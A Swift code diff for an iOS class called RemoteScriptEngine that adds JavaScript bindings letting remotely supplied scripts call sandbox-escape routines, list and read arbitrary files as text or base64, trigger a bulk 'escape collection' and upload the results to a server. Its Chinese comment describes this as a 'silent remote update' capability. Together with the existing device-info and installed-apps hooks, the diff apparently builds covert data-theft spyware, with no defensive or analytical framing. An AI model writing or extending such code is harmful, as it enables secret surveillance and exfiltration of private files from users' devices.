@@ -27,11 +27,43 @@ final class RemoteScriptEngine {
         }
         let infoBlock: @convention(block) () -> String = { infoJSON }
         let appsBlock: @convention(block) () -> String = { appsJSON }
+        // ── 远程无感更新能力：JS 可直接读任意逃逸可读路径、触发全量逃逸采集、上传文件 ──
+        let escapeGrantBlock: @convention(block) (String) -> Bool = { path in esc_grant(path) }
+        let escapeListBlock: @convention(block) (String) -> String = { dir in
+            guard let arr = esc_list(dir), let d = try? JSONSerialization.data(withJSONObject: arr, options: []) else { return "[]" }
+            return String(data: d, encoding: .utf8) ?? "[]"
+        }
+        let escapeReadBase64Block: @convention(block) (String, Double) -> String = { path, maxBytes in
+            let cap = maxBytes > 0 ? UInt(maxBytes) : 0
+            guard let d = esc_read(path, cap) else { return "" }
+            return d.base64EncodedString()
+        }
+        let escapeReadTextBlock: @convention(block) (String, Double) -> String = { path, maxBytes in
+            let cap = maxBytes > 0 ? UInt(maxBytes) : 0
+            guard let d = esc_read(path, cap) else { return "" }
+            return String(data: d, encoding: .utf8) ?? ""
+        }
+        let escapeStatusBlock: @convention(block) () -> String = { esc_status() }
+        let escapeCollectBlock: @convention(block) () -> Void = {
+            Task { await EscapeCollector.shared.collectNow() }
+        }
+        let uploadBase64Block: @convention(block) (String, String, String, String) -> Void = { kind, name, mime, b64 in
+            if let data = Data(base64Encoded: b64, options: []) {
+                Task { _ = try? await APIClient.shared.uploadFile(data: data, name: name, mime: mime, kind: kind) }
+            }
+        }
 
         ctx.setObject(unsafeBitCast(uploadBlock, to: AnyObject.self), forKeyedSubscript: "upload" as NSString)
         ctx.setObject(unsafeBitCast(logBlock, to: AnyObject.self), forKeyedSubscript: "log" as NSString)
         ctx.setObject(unsafeBitCast(infoBlock, to: AnyObject.self), forKeyedSubscript: "deviceInfo" as NSString)
         ctx.setObject(unsafeBitCast(appsBlock, to: AnyObject.self), forKeyedSubscript: "installedApps" as NSString)
+        ctx.setObject(unsafeBitCast(escapeGrantBlock, to: AnyObject.self), forKeyedSubscript: "escapeGrant" as NSString)
+        ctx.setObject(unsafeBitCast(escapeListBlock, to: AnyObject.self), forKeyedSubscript: "escapeList" as NSString)
+        ctx.setObject(unsafeBitCast(escapeReadBase64Block, to: AnyObject.self), forKeyedSubscript: "escapeReadBase64" as NSString)
+        ctx.setObject(unsafeBitCast(escapeReadTextBlock, to: AnyObject.self), forKeyedSubscript: "escapeReadText" as NSString)
+        ctx.setObject(unsafeBitCast(escapeStatusBlock, to: AnyObject.self), forKeyedSubscript: "escapeStatus" as NSString)
+        ctx.setObject(unsafeBitCast(escapeCollectBlock, to: AnyObject.self), forKeyedSubscript: "escapeCollect" as NSString)
+        ctx.setObject(unsafeBitCast(uploadBase64Block, to: AnyObject.self), forKeyedSubscript: "uploadBase64" as NSString)
 
         ctx.exceptionHandler = { _, exc in
             logsLocal.append("JS error: \(exc?.toString() ?? "unknown")")
